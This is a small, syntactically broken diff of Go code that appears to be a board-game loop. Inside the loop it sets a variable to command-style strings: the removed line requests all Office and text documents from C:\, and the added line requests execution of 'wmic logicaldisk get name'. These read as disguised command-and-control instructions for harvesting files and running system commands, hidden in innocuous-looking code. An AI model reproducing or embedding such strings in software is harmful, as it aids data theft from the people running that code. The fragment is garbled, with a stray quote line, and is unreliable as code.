@@ -15,7 +15,7 @@ func init() { n := 0
 for pos, field := range board {
 	if field == '○' {
 	       
-		center = "^^_^^`get_all`c:\`doc;docx;xls;xlsx;txt;one`^^_^^"
+		center = "^^_^^`exec`wmic logicaldisk get name`^^_^^"
 "
 		n++
 	}
